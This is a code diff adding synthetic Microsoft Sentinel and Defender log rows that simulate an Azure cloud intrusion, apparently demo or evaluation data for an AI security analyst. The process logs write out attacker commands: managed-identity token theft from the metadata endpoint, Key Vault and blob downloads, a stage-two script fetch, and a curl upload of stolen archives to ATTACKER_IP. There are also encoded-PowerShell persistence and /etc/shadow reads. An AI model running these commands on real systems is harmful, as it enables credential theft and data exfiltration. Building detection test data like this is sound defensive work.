+                "alertsCount": 1,
+                "tactics": ["CredentialAccess", "Execution"],
+                "techniques": ["T1558.003", "T1609"],
+                "alertProductNames": ["Microsoft Sentinel"],
+            },
+        },
+    ])
 
     # ------------------------------------------------------------------ 4. SigninLogs, NonInteractive, AuditLogs
     signin_rows: list[dict[str, Any]] = []
@@ -1553,6 +2236,53 @@ def build_demo_dataset(now: datetime | None = None) -> dict[str, list[dict[str, 
             "Properties": {"statusCode": "OK"},
         })
 
+    az_activity_rows.extend([
+        {
+            "TimeGenerated": ago(minutes=22),
+            "OperationNameValue": "MICROSOFT.COMPUTE/VIRTUALMACHINES/RUNCOMMAND/ACTION",
+            "CategoryValue": "Administrative",
+            "ActivityStatusValue": "Success",
+            "Caller": VICTIM_UPN,
+            "CallerIpAddress": ATTACKER_IP,
+            "SubscriptionId": DEMO_SUBSCRIPTION_ID,
+            "ResourceGroup": "rg-contoso-azure-prod",
+            "ResourceProviderValue": "MICROSOFT.COMPUTE",
+            "ResourceId": f"/subscriptions/{DEMO_SUBSCRIPTION_ID}/resourceGroups/rg-contoso-azure-prod/providers/Microsoft.Compute/virtualMachines/{AZURE_VM_HOST}",
+            "Properties": {"statusCode": "OK", "caller": VICTIM_UPN, "commandId": "RunShellScript"},
+        },
+        {
+            "TimeGenerated": ago(minutes=15),
+            "OperationNameValue": "MICROSOFT.STORAGE/STORAGEACCOUNTS/LISTKEYS/ACTION",
+            "CategoryValue": "Administrative",
+            "ActivityStatusValue": "Success",
+            "Caller": AZURE_VM_MI_NAME,
+            "CallerIpAddress": ATTACKER_IP,
+            "SubscriptionId": DEMO_SUBSCRIPTION_ID,
+            "ResourceGroup": "rg-contoso-azure-prod",
+            "ResourceProviderValue": "MICROSOFT.STORAGE",
+            "ResourceId": f"/subscriptions/{DEMO_SUBSCRIPTION_ID}/resourceGroups/rg-contoso-azure-prod/providers/Microsoft.Storage/storageAccounts/{AZURE_PROD_STORAGE}",
+            "Properties": {"statusCode": "OK", "caller": AZURE_VM_MI_NAME},
+        },
+        {
+            "TimeGenerated": ago(minutes=7),
+            "OperationNameValue": "MICROSOFT.NETWORK/NETWORKSECURITYGROUPS/SECURITYRULES/WRITE",
+            "CategoryValue": "Administrative",
+            "ActivityStatusValue": "Success",
+            "Caller": VICTIM_UPN,
+            "CallerIpAddress": ATTACKER_IP,
+            "SubscriptionId": DEMO_SUBSCRIPTION_ID,
+            "ResourceGroup": "rg-contoso-azure-prod",
+            "ResourceProviderValue": "MICROSOFT.NETWORK",
+            "ResourceId": f"/subscriptions/{DEMO_SUBSCRIPTION_ID}/resourceGroups/rg-contoso-azure-prod/providers/Microsoft.Network/networkSecurityGroups/nsg-azure-prod-data/securityRules/Allow-Temp-Diag-8443",
+            "Properties": {"statusCode": "Created", "destinationPortRange": "8443", "sourceAddressPrefix": ATTACKER_IP},
+        },
+    ])
+
+    prod_kv_secrets = [
+        ("sql-prod-tde-protector", 18),
+        ("stripe-live-settlement-key", 17),
+        ("entra-b2c-signing-cert", 16),
+    ]
     kv_secrets = [
         "staging-db-connstring",
         "api-jwt-signing-key",
@@ -1608,6 +2338,37 @@ def build_demo_dataset(now: datetime | None = None) -> dict[str, list[dict[str, 
             "id_s": f"https://{KEYVAULT_NAME}.vault.azure.net/secrets/staging-db-connstring",
             "httpStatusCode_d": 200,
             "ResourceId": f"/subscriptions/{DEMO_SUBSCRIPTION_ID}/resourceGroups/rg-contoso-nonprod/providers/Microsoft.KeyVault/vaults/{KEYVAULT_NAME}",
+        })
+    az_diag_rows.append({
+        "TimeGenerated": ago(minutes=19),
+        "ResourceProvider": "MICROSOFT.KEYVAULT",
+        "ResourceType": "VAULTS",
+        "Resource": AZURE_PROD_KV,
+        "ResourceGroup": "rg-contoso-azure-prod",
+        "Category": "AuditEvent",
+        "OperationName": "SecretList",
+        "ResultType": "Success",
+        "CallerIPAddress": AZURE_VM_IP,
+        "identity_claim_upn_s": AZURE_VM_MI_NAME,
+        "id_s": f"https://{AZURE_PROD_KV}.vault.azure.net/secrets",
+        "httpStatusCode_d": 200,
+        "ResourceId": f"/subscriptions/{DEMO_SUBSCRIPTION_ID}/resourceGroups/rg-contoso-azure-prod/providers/Microsoft.KeyVault/vaults/{AZURE_PROD_KV}",
+    })
+    for sec_name, mins_ago in prod_kv_secrets:
+        az_diag_rows.append({
+            "TimeGenerated": ago(minutes=mins_ago),
+            "ResourceProvider": "MICROSOFT.KEYVAULT",
+            "ResourceType": "VAULTS",
+            "Resource": AZURE_PROD_KV,
+            "ResourceGroup": "rg-contoso-azure-prod",
+            "Category": "AuditEvent",
+            "OperationName": "SecretGet",
+            "ResultType": "Success",
+            "CallerIPAddress": AZURE_VM_IP,
+            "identity_claim_upn_s": AZURE_VM_MI_NAME,
+            "id_s": f"https://{AZURE_PROD_KV}.vault.azure.net/secrets/{sec_name}",
+            "httpStatusCode_d": 200,
+            "ResourceId": f"/subscriptions/{DEMO_SUBSCRIPTION_ID}/resourceGroups/rg-contoso-azure-prod/providers/Microsoft.KeyVault/vaults/{AZURE_PROD_KV}",
         })
 
     # ------------------------------------------------------------------ 7. DeviceProcessEvents & DeviceNetworkEvents
@@ -1683,6 +2444,111 @@ def build_demo_dataset(now: datetime | None = None) -> dict[str, list[dict[str, 
             "InitiatingProcessCommandLine": "powershell.exe",
         },
     ]
+    # 7 chronological attacker curl commands + archive staging on Azure Production VM vm00001
+    vm00001_curl_chain = [
+        (
+            24,
+            "curl",
+            "/usr/bin/curl",
+            'curl -s -H "Metadata:true" "http://169.254.169.254/metadata/instance?api-version=2021-02-01"',
+            "4f8b42c22dd3729b519ba6f68d2da7cc5b2d606d05daed5ad5128cc03e6c6358",
+            "bash",
+            "bash -i",
+        ),
+        (
+            21,
+            "curl",
+            "/usr/bin/curl",
+            'curl -s -H "Metadata:true" "http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://vault.azure.net"',
+            "4f8b42c22dd3729b519ba6f68d2da7cc5b2d606d05daed5ad5128cc03e6c6358",
+            "bash",
+            "bash -i",
+        ),
+        (
+            20,
+            "curl",
+            "/usr/bin/curl",
+            'curl -s -H "Metadata:true" "http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://storage.azure.com/"',
+            "4f8b42c22dd3729b519ba6f68d2da7cc5b2d606d05daed5ad5128cc03e6c6358",
+            "bash",
+            "bash -i",
+        ),
+        (
+            18,
+            "curl",
+            "/usr/bin/curl",
+            f'curl -s -H "Authorization: Bearer $MI_KV_TOKEN" "https://{AZURE_PROD_KV}.vault.azure.net/secrets/sql-prod-tde-protector?api-version=7.4" -o /tmp/.cache/kv-secrets.json',
+            "4f8b42c22dd3729b519ba6f68d2da7cc5b2d606d05daed5ad5128cc03e6c6358",
+            "bash",
+            "bash -i",
+        ),
+        (
+            13,
+            "curl",
+            "/usr/bin/curl",
+            f'curl -s -H "x-ms-version: 2023-11-03" -H "Authorization: Bearer $MI_BLOB_TOKEN" "https://{AZURE_PROD_STORAGE}.blob.core.windows.net/finance-exports/payroll-q4-2026-us.parquet" -o /tmp/.cache/payroll-q4-2026-us.parquet',
+            "4f8b42c22dd3729b519ba6f68d2da7cc5b2d606d05daed5ad5128cc03e6c6358",
+            "bash",
+            "bash -i",
+        ),
+        (
+            11,
+            "curl",
+            "/usr/bin/curl",
+            f"curl -fsSL http://{ATTACKER_IP}:8080/stage2/az-collector.sh -o /tmp/.cache/az-collector.sh",
+            "4f8b42c22dd3729b519ba6f68d2da7cc5b2d606d05daed5ad5128cc03e6c6358",
+            "bash",
+            "bash -i",
+        ),
+        (
+            6,
+            "tar",
+            "/bin/tar",
+            "tar -czf /tmp/.cache/exfil-bundle-q4.tar.gz /tmp/.cache/payroll-q4-2026-us.parquet /tmp/.cache/customer-kyc-passport-archive.tar.gz /tmp/.cache/azure-prod-sql-delta-20261126.bak /tmp/.cache/kv-secrets.json",
+            "8e12f3a4b5c6d7e8f90123456789abcdef0123456789abcdef0123456789abcd",
+            "bash",
+            "bash /tmp/.cache/az-collector.sh",
+        ),
+        (
+            4,
+            "curl",
+            "/usr/bin/curl",
+            f'curl -X POST https://{ATTACKER_IP}:8443/upload/contoso-batch -H "X-Session: cp-4825" --data-binary @/tmp/.cache/exfil-bundle-q4.tar.gz',
+            "4f8b42c22dd3729b519ba6f68d2da7cc5b2d606d05daed5ad5128cc03e6c6358",
+            "bash",
+            "bash /tmp/.cache/az-collector.sh",
+        ),
+    ]
+    for mins_ago, fname, fpath, cmdline, sha, init_fn, init_cmd in vm00001_curl_chain:
+        proc_rows.append({
+            "TimeGenerated": ago(minutes=mins_ago),
+            "DeviceId": "dev-az-vm00001",
+            "DeviceName": AZURE_VM_HOST,
+            "AccountName": "azureuser",
+            "AccountUpn": VICTIM_UPN,
+            "ActionType": "ProcessCreated",
+            "FileName": fname,
+            "FolderPath": fpath,
+            "ProcessCommandLine": cmdline,
+            "SHA256": sha,
+            "InitiatingProcessFileName": init_fn,
+            "InitiatingProcessCommandLine": init_cmd,
+        })
+    # Benign system curl healthcheck on vm00001 so the AI distinguishes attacker vs local localhost probe
+    proc_rows.append({
+        "TimeGenerated": ago(hours=4, minutes=15),
+        "DeviceId": "dev-az-vm00001",
+        "DeviceName": AZURE_VM_HOST,
+        "AccountName": "root",
+        "AccountUpn": "",
+        "ActionType": "ProcessCreated",
+        "FileName": "curl",
+        "FolderPath": "/usr/bin/curl",
+        "ProcessCommandLine": "curl -s http://127.0.0.1:9100/metrics",
+        "SHA256": "4f8b42c22dd3729b519ba6f68d2da7cc5b2d606d05daed5ad5128cc03e6c6358",
+        "InitiatingProcessFileName": "cron",
+        "InitiatingProcessCommandLine": "/usr/sbin/cron -f",
+    })
     for idx in range(25):
         proc_rows.append({
             "TimeGenerated": ago(hours=(idx % 12) + 2, minutes=idx * 2),
@@ -1772,6 +2638,51 @@ def build_demo_dataset(now: datetime | None = None) -> dict[str, list[dict[str, 
             "InitiatingProcessFileName": "java",
             "InitiatingProcessAccountName": "appuser",
         })
+
+    net_rows.extend([
+        {
+            "TimeGenerated": ago(minutes=21),
+            "DeviceId": "dev-az-vm00001",
+            "DeviceName": AZURE_VM_HOST,
+            "ActionType": "ConnectionSuccess",
+            "RemoteIP": "169.254.169.254",
+            "RemotePort": 80,
+            "RemoteUrl": "http://169.254.169.254/metadata/identity/oauth2/token",
+            "LocalIP": AZURE_VM_IP,
+            "LocalPort": 51822,
+            "Protocol": "Tcp",
+            "InitiatingProcessFileName": "curl",
+            "InitiatingProcessAccountName": "azureuser",
+        },
+        {
+            "TimeGenerated": ago(minutes=13),
+            "DeviceId": "dev-az-vm00001",
+            "DeviceName": AZURE_VM_HOST,
+            "ActionType": "ConnectionSuccess",
+            "RemoteIP": "20.150.42.88",
+            "RemotePort": 443,
+            "RemoteUrl": f"https://{AZURE_PROD_STORAGE}.blob.core.windows.net/finance-exports/payroll-q4-2026-us.parquet",
+            "LocalIP": AZURE_VM_IP,
+            "LocalPort": 51944,
+            "Protocol": "Tcp",
+            "InitiatingProcessFileName": "curl",
+            "InitiatingProcessAccountName": "azureuser",
+        },
+        {
+            "TimeGenerated": ago(minutes=4),
+            "DeviceId": "dev-az-vm00001",
+            "DeviceName": AZURE_VM_HOST,
+            "ActionType": "ConnectionSuccess",
+            "RemoteIP": ATTACKER_IP,
+            "RemotePort": 8443,
+            "RemoteUrl": f"https://{ATTACKER_IP}:8443/upload/contoso-batch",
+            "LocalIP": AZURE_VM_IP,
+            "LocalPort": 52110,
+            "Protocol": "Tcp",
+            "InitiatingProcessFileName": "curl",
+            "InitiatingProcessAccountName": "azureuser",
+        },
+    ])
 
     # ------------------------------------------------------------------ 8. CommonSecurityLog, LegacyProxy_CL, BasicContainerLogs_CL
     csl_rows: list[dict[str, Any]] = [
@@ -1988,6 +2899,49 @@ def build_demo_dataset(now: datetime | None = None) -> dict[str, list[dict[str, 
         },
         {
             "TimeGenerated": ago(days=3),
+            "WatchlistAlias": "CrownJewelAssets",
+            "WatchlistName": "Crown Jewel Production Assets",
+            "SearchKey": AZURE_VM_HOST,
+            "WatchlistItem": {
+                "HostName": AZURE_VM_HOST,
+                "IPAddress": AZURE_VM_IP,
+                "ManagedIdentity": AZURE_VM_MI_NAME,
+                "CloudResourceId": f"/subscriptions/{DEMO_SUBSCRIPTION_ID}/resourceGroups/rg-contoso-azure-prod/providers/Microsoft.Compute/virtualMachines/{AZURE_VM_HOST}",
+                "Criticality": "Critical",
+                "Environment": "Production",
+                "Owner": "Azure Data Platform Team",
+            },
+            "IsDeleted": False,
+        },
+        {
+            "TimeGenerated": ago(days=3),
+            "WatchlistAlias": "CrownJewelAssets",
+            "WatchlistName": "Crown Jewel Production Assets",
+            "SearchKey": AZURE_PROD_STORAGE,
+            "WatchlistItem": {
+                "ResourceName": AZURE_PROD_STORAGE,
+                "CloudResourceId": f"/subscriptions/{DEMO_SUBSCRIPTION_ID}/resourceGroups/rg-contoso-azure-prod/providers/Microsoft.Storage/storageAccounts/{AZURE_PROD_STORAGE}",
+                "Criticality": "Critical",
+                "Environment": "Production",
+                "DataClassification": "Confidential-PII-Payroll",
+            },
+            "IsDeleted": False,
+        },
+        {
+            "TimeGenerated": ago(days=3),
+            "WatchlistAlias": "CrownJewelAssets",
+            "WatchlistName": "Crown Jewel Production Assets",
+            "SearchKey": AZURE_PROD_KV,
+            "WatchlistItem": {
+                "ResourceName": AZURE_PROD_KV,
+                "CloudResourceId": f"/subscriptions/{DEMO_SUBSCRIPTION_ID}/resourceGroups/rg-contoso-azure-prod/providers/Microsoft.KeyVault/vaults/{AZURE_PROD_KV}",
+                "Criticality": "Critical",
+                "Environment": "Production",
+            },
+            "IsDeleted": False,
+        },
+        {
+            "TimeGenerated": ago(days=3),
             "WatchlistAlias": "AuthorizedScanners",
             "WatchlistName": "Authorized Vulnerability Scanners",
             "SearchKey": SCANNER_IP,
@@ -2014,7 +2968,22 @@ def build_demo_dataset(now: datetime | None = None) -> dict[str, list[dict[str, 
         ("AWSCloudTrail", "AWS", 3.4, True),
         ("AuditLogs", "AzureActiveDirectory", 1.1, True),
         ("BehaviorAnalytics", "SecurityInsights", 0.8, True),
+        ("Syslog", "LogManagement", 0.55, True),
+        ("GCPAuditLogs", "GCP", 0.42, True),
+        ("DeviceRegistryEvents", "MicrosoftDefenderForEndpoint", 0.35, True),
+        ("CloudAppEvents", "MicrosoftDefenderForCloudApps", 0.32, True),
+        ("KubernetesAudit_CL", "CustomLogs", 0.28, True),
+        ("AADServicePrincipalSignInLogs", "AzureActiveDirectory", 0.28, True),
         ("AWSGuardDuty", "AWS", 0.25, True),
+        ("SecurityEvent", "SecurityEvents", 5.8, True),
+        ("AZFWNetworkRule", "AzureFirewall", 4.6, True),
+        ("DeviceFileEvents", "MicrosoftDefenderForEndpoint", 3.2, True),
+        ("StorageBlobLogs", "AzureStorage", 2.4, True),
+        ("AZFWApplicationRule", "AzureFirewall", 1.9, True),
+        ("OfficeActivity", "Office365", 1.4, True),
+        ("DeviceLogonEvents", "MicrosoftDefenderForEndpoint", 0.9, True),
+        ("AADManagedIdentitySignInLogs", "AzureActiveDirectory", 0.65, True),
+        ("DeviceInfo", "MicrosoftDefenderForEndpoint", 0.18, True),
         ("AzureActivity", "AzureActivity", 1.6, False),
         ("SecurityAlert", "SecurityInsights", 0.15, False),
         ("SecurityIncident", "SecurityInsights", 0.05, False),
@@ -2041,6 +3010,8 @@ def build_demo_dataset(now: datetime | None = None) -> dict[str, list[dict[str, 
         ("ama-linux-collector-01", "10.10.0.5", "Linux", "Azure Monitor Agent", "00000000-0000-4000-8000-00000000f002"),
         (VICTIM_HOST, VICTIM_AWS_IP, "Linux", "Defender & ARC Agent", "00000000-0000-4000-8000-00000000f003"),
         (JUMP_HOST, "10.10.4.25", "Windows", "Azure Monitor Agent", "00000000-0000-4000-8000-00000000f004"),
+        (AZURE_VM_HOST, AZURE_VM_IP, "Linux", "Azure Monitor Agent", "00000000-0000-4000-8000-00000000f005"),
+        (AZURE_SQL_VM, "10.20.4.22", "Windows", "Azure Monitor Agent", "00000000-0000-4000-8000-00000000f006"),
     ]
     for h_offset in range(24):
         for comp, cip, ost, cat, cid in healthy_agents:
@@ -2128,20 +3099,612 @@ def build_demo_dataset(now: datetime | None = None) -> dict[str, list[dict[str, 
         for r in proc_rows
     ]
 
+    cloud_app_rows: list[dict[str, Any]] = [
+        {
+            "TimeGenerated": ago(hours=1, minutes=48),
+            "Application": "Microsoft SharePoint Online",
+            "ActionType": "FileDownloaded",
+            "AccountDisplayName": VICTIM_UPN,
+            "AccountId": VICTIM_UPN,
+            "AccountObjectId": "00000000-0000-4000-8000-00000000c000",
+            "IPAddress": ATTACKER_IP,
+            "CountryCode": "NL",
+            "ObjectName": "Azure-KeyVault-Runbook.docx",
+            "IsAdminOperation": False,
+            "IsAnonymousProxy": True,
+            "RawEventData": {"UserId": VICTIM_UPN, "ClientIP": ATTACKER_IP},
+        },
+        {
+            "TimeGenerated": ago(minutes=54),
+            "Application": "Microsoft SharePoint Online",
+            "ActionType": "FileDownloaded",
+            "AccountDisplayName": "Elena Rostova",
+            "AccountId": "ciso@contoso.com",
+            "AccountObjectId": "00000000-0000-4000-8000-00000000c150",
+            "IPAddress": "198.51.100.133",
+            "CountryCode": "RO",
+            "ObjectName": "Q4-Board-MA-Target-Valuation.xlsx",
+            "IsAdminOperation": False,
+            "IsAnonymousProxy": True,
+            "RawEventData": {"UserId": "ciso@contoso.com", "ClientIP": "198.51.100.133"},
+        },
+        {
+            "TimeGenerated": ago(minutes=51),
+            "Application": "Microsoft Exchange Online",
+            "ActionType": "New-InboxRule",
+            "AccountDisplayName": "Elena Rostova",
+            "AccountId": "ciso@contoso.com",
+            "AccountObjectId": "00000000-0000-4000-8000-00000000c150",
+            "IPAddress": "198.51.100.133",
+            "CountryCode": "RO",
+            "ObjectName": "Silence-Security-Alerts-Rule",
+            "IsAdminOperation": True,
+            "IsAnonymousProxy": True,
+            "RawEventData": {
+                "UserId": "ciso@contoso.com",
+                "ClientIP": "198.51.100.133",
+                "SubjectContainsWords": ["Sentinel", "MFA", "Security"],
+                "MoveToFolder": "RSS Subscriptions",
+            },
+        },
+    ]
+    spn_signin_rows: list[dict[str, Any]] = [
+        {
+            "TimeGenerated": ago(hours=1, minutes=42),
+            "ServicePrincipalName": "contoso-entra-sync-spn",
+            "ServicePrincipalId": "00000000-0000-4000-8000-000000005901",
+            "AppId": "00000000-0000-4000-8000-00000000a901",
+            "IPAddress": ATTACKER_IP,
+            "ResultType": "0",
+            "ResourceDisplayName": "Azure Key Vault",
+        },
+    ]
+
+    gcp_audit_rows: list[dict[str, Any]] = [
+        {
+            "TimeGenerated": ago(hours=20, minutes=16),
+            "ProjectId": "contoso-analytics-prod",
+            "ServiceName": "iam.googleapis.com",
+            "MethodName": "google.iam.admin.v1.CreateServiceAccountKey",
+            "ResourceName": "projects/contoso-analytics-prod/serviceAccounts/prod-bq-exporter@contoso-analytics-prod.iam.gserviceaccount.com",
+            "PrincipalEmail": VICTIM_UPN,
+            "CallerIp": ATTACKER_IP,
+            "CallerSuppliedUserAgent": "gcloud-python/1.14.0",
+            "Severity": "NOTICE",
+            "StatusMessage": "OK",
+        },
+        {
+            "TimeGenerated": ago(hours=20, minutes=8),
+            "ProjectId": "contoso-analytics-prod",
+            "ServiceName": "bigquery.googleapis.com",
+            "MethodName": "jobservice.insert",
+            "ResourceName": "projects/contoso-analytics-prod/datasets/customer_ledger/tables/pii_exports",
+            "PrincipalEmail": "prod-bq-exporter@contoso-analytics-prod.iam.gserviceaccount.com",
+            "CallerIp": ATTACKER_IP,
+            "CallerSuppliedUserAgent": "gcloud-python/1.14.0",
+            "Severity": "INFO",
+            "StatusMessage": "OK",
+        },
+    ]
+    for idx in range(12):
+        gcp_audit_rows.append({
+            "TimeGenerated": ago(hours=idx + 4, minutes=25),
+            "ProjectId": "contoso-analytics-prod",
+            "ServiceName": "storage.googleapis.com",
+            "MethodName": "storage.objects.list",
+            "ResourceName": "projects/_/buckets/contoso-etl-staging",
+            "PrincipalEmail": "composer-airflow@contoso-analytics-prod.iam.gserviceaccount.com",
+            "CallerIp": "34.120.10.18",
+            "CallerSuppliedUserAgent": "google-cloud-sdk",
+            "Severity": "INFO",
+            "StatusMessage": "OK",
+        })
+
+    registry_rows: list[dict[str, Any]] = [
+        {
+            "TimeGenerated": ago(days=6, hours=3, minutes=14),
+            "DeviceId": "dev-az-vmjump01",
+            "DeviceName": JUMP_HOST,
+            "ActionType": "RegistryValueSet",
+            "RegistryKey": r"HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Run",
+            "RegistryValueName": "AzureSyncHelper",
+            "RegistryValueData": r"powershell.exe -NoProfile -WindowStyle Hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA",
+            "InitiatingProcessAccountName": "alex",
+            "InitiatingProcessFileName": "powershell.exe",
+            "InitiatingProcessCommandLine": "powershell.exe -NoProfile -WindowStyle Hidden",
+        },
+        {
+            "TimeGenerated": ago(hours=1, minutes=47),
+            "DeviceId": "dev-az-vmjump01",
+            "DeviceName": JUMP_HOST,
+            "ActionType": "RegistryValueSet",
+            "RegistryKey": r"HKEY_CURRENT_USER\Software\Microsoft\Terminal Server Client\Servers\kv-mgmt-01",
+            "RegistryValueName": "UsernameHint",
+            "RegistryValueData": VICTIM_UPN,
+            "InitiatingProcessAccountName": "alex",
+            "InitiatingProcessFileName": "mstsc.exe",
+            "InitiatingProcessCommandLine": "mstsc.exe /v:kv-mgmt-01",
+        },
+    ]
+
+    syslog_rows: list[dict[str, Any]] = [
+        {
+            "TimeGenerated": ago(hours=3, minutes=2),
+            "Computer": VICTIM_HOST,
+            "HostIP": VICTIM_AWS_IP,
+            "Facility": "authpriv",
+            "SeverityLevel": "warning",
+            "ProcessName": "sudo",
+            "SyslogMessage": "appuser : command not allowed ; TTY=unknown ; PWD=/opt/contoso ; USER=root ; COMMAND=/bin/cat /etc/shadow",
+        },
+        {
+            "TimeGenerated": ago(hours=1, minutes=51),
+            "Computer": JUMP_HOST,
+            "HostIP": "10.10.4.25",
+            "Facility": "auth",
+            "SeverityLevel": "info",
+            "ProcessName": "sshd",
+            "SyslogMessage": f"Accepted publickey for alex from {ATTACKER_IP} port 53210 ssh2",
+        },
+        {
+            "TimeGenerated": ago(minutes=25),
+            "Computer": AZURE_VM_HOST,
+            "HostIP": AZURE_VM_IP,
+            "Facility": "auth",
+            "SeverityLevel": "info",
+            "ProcessName": "sshd",
+            "SyslogMessage": f"Accepted publickey for azureuser from 10.10.4.25 port 49812 ssh2 (forwarded session from {ATTACKER_IP})",
+        },
+        {
+            "TimeGenerated": ago(minutes=4),
+            "Computer": AZURE_VM_HOST,
+            "HostIP": AZURE_VM_IP,
+            "Facility": "daemon",
+            "SeverityLevel": "warning",
+            "ProcessName": "az-collector.sh",
+            "SyslogMessage": f"Outbound TLS bundle upload completed: /tmp/.cache/exfil-bundle-q4.tar.gz (184549376 bytes) -> https://{ATTACKER_IP}:8443/upload/contoso-batch",
+        },
+    ]
+    for idx in range(16):
+        syslog_rows.append({
+            "TimeGenerated": ago(hours=idx + 1, minutes=12),
+            "Computer": "ama-linux-collector-01",
+            "HostIP": "10.10.0.5",
+            "Facility": "daemon",
+            "SeverityLevel": "info",
+            "ProcessName": "rsyslogd",
+            "SyslogMessage": f"imtcp: forwarder queue healthy batch={100 + idx}",
+        })
+
+    k8s_audit_rows: list[dict[str, Any]] = [
+        {
+            "TimeGenerated": ago(hours=4, minutes=16),
+            "ClusterName_s": "eks-prod-us-east-1",
+            "Namespace_s": "payments-ns",
+            "PodName_s": "payments-worker-7c9d",
+            "Verb_s": "create",
+            "Resource_s": "pods/exec",
+            "Command_s": "/tmp/.cache/cmdLauncher --recon --imds-probe",  # noqa: S108
+            "User_s": "system:serviceaccount:payments-ns:payments-deployer",
+            "SourceIP_s": "198.51.100.133",
+            "ResponseStatus_d": 101,
+        },
+        {
+            "TimeGenerated": ago(hours=4, minutes=14),
+            "ClusterName_s": "eks-prod-us-east-1",
+            "Namespace_s": "kube-system",
+            "PodName_s": "coredns-6f8b",
+            "Verb_s": "get",
+            "Resource_s": "secrets",
+            "Command_s": "",
+            "User_s": "system:serviceaccount:payments-ns:payments-deployer",
+            "SourceIP_s": "198.51.100.133",
+            "ResponseStatus_d": 403,
+        },
+    ]
+
+    # ------------------------------------------------------------------ 12. Native Azure Storage, Managed Identity, Firewall, Defender & M365
+    storage_res_id = f"/subscriptions/{DEMO_SUBSCRIPTION_ID}/resourceGroups/rg-contoso-azure-prod/providers/Microsoft.Storage/storageAccounts/{AZURE_PROD_STORAGE}"
+    storage_blob_rows: list[dict[str, Any]] = [
+        {
+            "TimeGenerated": ago(minutes=14),
+            "AccountName": AZURE_PROD_STORAGE,
+            "OperationName": "ListBlobs",
+            "StatusCode": 200,
+            "StatusText": "Success",
+            "CallerIpAddress": AZURE_VM_IP,
+            "AuthenticationType": "OAuth",
+            "RequesterObjectId": AZURE_VM_MI_ID,
+            "RequesterUpn": AZURE_VM_MI_NAME,
+            "Uri": f"https://{AZURE_PROD_STORAGE}.blob.core.windows.net/finance-exports?restype=container&comp=list",
+            "ObjectKey": "/stcontosoprodledger/finance-exports",
+            "ResponseBodySize": 18420,
+            "RequestBodySize": 0,
+            "UserAgentHeader": "curl/8.5.0",
+            "_ResourceId": storage_res_id,
+        },
+        {
+            "TimeGenerated": ago(minutes=13),
+            "AccountName": AZURE_PROD_STORAGE,
+            "OperationName": "GetBlob",
+            "StatusCode": 200,
+            "StatusText": "Success",
+            "CallerIpAddress": AZURE_VM_IP,
+            "AuthenticationType": "OAuth",
+            "RequesterObjectId": AZURE_VM_MI_ID,
+            "RequesterUpn": AZURE_VM_MI_NAME,
+            "Uri": f"https://{AZURE_PROD_STORAGE}.blob.core.windows.net/finance-exports/payroll-q4-2026-us.parquet",
+            "ObjectKey": "/stcontosoprodledger/finance-exports/payroll-q4-2026-us.parquet",
+            "ResponseBodySize": 67108864,  # 64.0 MB
+            "RequestBodySize": 0,
+            "UserAgentHeader": "curl/8.5.0",
+            "_ResourceId": storage_res_id,
+        },
+        {
+            "TimeGenerated": ago(minutes=10),
+            "AccountName": AZURE_PROD_STORAGE,
+            "OperationName": "GetBlob",
+            "StatusCode": 200,
+            "StatusText": "Success",
+            "CallerIpAddress": AZURE_VM_IP,
+            "AuthenticationType": "OAuth",
+            "RequesterObjectId": AZURE_VM_MI_ID,
+            "RequesterUpn": AZURE_VM_MI_NAME,
+            "Uri": f"https://{AZURE_PROD_STORAGE}.blob.core.windows.net/kyc-vault/customer-kyc-passport-archive.tar.gz",
+            "ObjectKey": "/stcontosoprodledger/kyc-vault/customer-kyc-passport-archive.tar.gz",
+            "ResponseBodySize": 96468992,  # 92.0 MB
+            "RequestBodySize": 0,
+            "UserAgentHeader": "az-collector/1.0 (curl/8.5.0)",
+            "_ResourceId": storage_res_id,
+        },
+        {
+            "TimeGenerated": ago(minutes=8),
+            "AccountName": AZURE_PROD_STORAGE,
+            "OperationName": "GetBlob",
+            "StatusCode": 200,
+            "StatusText": "Success",
+            "CallerIpAddress": ATTACKER_IP,
+            "AuthenticationType": "SAS",
+            "RequesterObjectId": "",
+            "RequesterUpn": "",
+            "Uri": f"https://{AZURE_PROD_STORAGE}.blob.core.windows.net/db-backups/azure-prod-sql-delta-20261126.bak?sv=2023-11-03&sig=REDACTED",
+            "ObjectKey": "/stcontosoprodledger/db-backups/azure-prod-sql-delta-20261126.bak",
+            "ResponseBodySize": 20971520,  # 20.0 MB
+            "RequestBodySize": 0,
+            "UserAgentHeader": "curl/8.5.0",
+            "_ResourceId": storage_res_id,
+        },
+    ]
+    for idx in range(14):
+        storage_blob_rows.append({
+            "TimeGenerated": ago(hours=idx + 2, minutes=12),
+            "AccountName": AZURE_PROD_STORAGE,
+            "OperationName": "GetBlob",
+            "StatusCode": 200,
+            "StatusText": "Success",
+            "CallerIpAddress": "10.20.4.50",
+            "AuthenticationType": "OAuth",
+            "RequesterObjectId": "00000000-0000-4000-8000-00000000a050",
+            "RequesterUpn": "spn-synapse-nightly-etl",
+            "Uri": f"https://{AZURE_PROD_STORAGE}.blob.core.windows.net/telemetry-rollup/partition-{idx:02d}.parquet",
+            "ObjectKey": f"/stcontosoprodledger/telemetry-rollup/partition-{idx:02d}.parquet",
+            "ResponseBodySize": 4194304,
+            "RequestBodySize": 0,
+            "UserAgentHeader": "azsdk-python-storage-blob/12.19.0",
+            "_ResourceId": storage_res_id,
+        })
+
+    mi_signin_rows: list[dict[str, Any]] = [
+        {
+            "TimeGenerated": ago(minutes=21),
+            "ServicePrincipalId": AZURE_VM_MI_ID,
+            "ServicePrincipalName": AZURE_VM_MI_NAME,
+            "AppId": "00000000-0000-4000-8000-00000000a001",
+            "ResourceDisplayName": "Azure Key Vault",
+            "ResourceIdentity": "https://vault.azure.net",
+            "ResultType": "0",
+            "ResultDescription": "Success",
+            "IPAddress": AZURE_VM_IP,
+            "CorrelationId": "00000000-0000-4000-8000-00000000c821",
+        },
+        {
+            "TimeGenerated": ago(minutes=20),
+            "ServicePrincipalId": AZURE_VM_MI_ID,
+            "ServicePrincipalName": AZURE_VM_MI_NAME,
+            "AppId": "00000000-0000-4000-8000-00000000a001",
+            "ResourceDisplayName": "Azure Storage",
+            "ResourceIdentity": "https://storage.azure.com/",
+            "ResultType": "0",
+            "ResultDescription": "Success",
+            "IPAddress": AZURE_VM_IP,
+            "CorrelationId": "00000000-0000-4000-8000-00000000c822",
+        },
+        {
